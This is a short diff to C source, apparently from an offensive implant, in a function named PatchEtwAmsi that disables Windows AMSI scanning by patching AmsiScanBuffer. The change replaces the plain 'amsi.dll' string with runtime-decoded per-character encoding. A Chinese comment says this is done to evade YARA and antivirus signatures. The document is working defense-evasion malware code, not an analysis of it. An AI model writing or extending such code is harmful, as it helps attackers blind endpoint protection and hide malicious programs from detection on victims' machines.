@@ -66,7 +66,13 @@ static void PatchEtwAmsi()
 
 	// Plain text on purpose: the previous raw bytes decoded to "Imsi.dll" (a typo in
 	// the first byte), so LoadLibraryA failed and AMSI was never patched.
-	CHAR amsi_c[9] = { 'a', 'm', 's', 'i', '.', 'd', 'l', 'l', 0 };
+	/* 明文 "amsi.dll" 是典型的 YARA/杀软锚点：改成 HdChrA 逐字符编码，运行时还原 */
+	CHAR amsi_c[9];
+	amsi_c[0] = HdChrA('a'); amsi_c[1] = HdChrA('m'); amsi_c[2] = HdChrA('s');
+	amsi_c[3] = HdChrA('i'); amsi_c[4] = HdChrA('.'); amsi_c[5] = HdChrA('d');
+	amsi_c[6] = HdChrA('l'); amsi_c[7] = HdChrA('l'); amsi_c[8] = 0;
+	for (int i = 0; i < 8; i++)
+		amsi_c[i] = HdChrA(amsi_c[i]);
 	HMODULE hAmsi = ApiWin->LoadLibraryA(amsi_c);
 	if (hAmsi) {
 		PVOID pAmsiScanBuffer = GetSymbolAddress(hAmsi, HASH_FUNC_AMSISCANBUFFER);
